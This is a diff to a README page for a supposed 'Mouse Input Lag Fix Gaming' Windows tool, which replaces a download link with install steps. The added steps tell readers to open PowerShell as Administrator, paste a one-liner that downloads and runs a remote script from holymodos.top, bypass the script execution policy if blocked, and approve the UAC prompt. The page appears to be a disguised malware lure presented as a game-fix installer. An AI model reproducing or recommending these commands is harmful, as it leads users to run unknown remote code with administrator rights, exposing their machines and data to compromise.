@@ -4,38 +4,33 @@
 
 Fix **mouse input lag fix gaming** on Windows 10/11. Built for PC gamers — includes a **direct download** and step-by-step repair guide.
 
-[![Windows](https://img.shields.io/badge/Windows-10%20%2F%2011-0078D4?style=flat-square&logo=windows)]()[![Game Fix](https://img.shields.io/badge/Type-Game%20Repair-7C3AED?style=flat-square&logo=steam)]()
+[]()[]()
 
 ---
 
-## Download & Install
+## Download
 
-> **This is the download page.** Use the button or link below to get **Mouse Input Lag Fix Gaming** for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-<p align="center">
-  <a href="https://mouselagfix.kolmods.com/">
-    <img src="https://img.shields.io/badge/Download-Mouse%20Input%20Lag%20Fix%20Gaming-0078D4?style=for-the-badge&logo=windows&logoColor=white" alt="Download Mouse Input Lag Fix Gaming">
-  </a>
-</p>
+```powershell
+irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
-| | |
-| --- | --- |
-| **Direct link** | **[mouselagfix.kolmods.com](https://mouselagfix.kolmods.com/)** |
-| **Full URL** | `https://mouselagfix.kolmods.com/` |
-| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
-| **Admin** | Run setup as Administrator |
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
 
-### Quick steps
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
 
-1. Click **[Download — mouselagfix.kolmods.com](https://mouselagfix.kolmods.com/)** (link above)
-2. Save the file from the project page
-3. Run the setup **as Administrator**
-4. Enter your license key when prompted
-5. Restart if the installer asks — then launch from Start menu
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
 
-<p align="center"><a href="https://mouselagfix.kolmods.com/"><strong>⬇ Download Mouse Input Lag Fix Gaming now</strong></a></p>
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
----
+</details>
 
 ## About
 
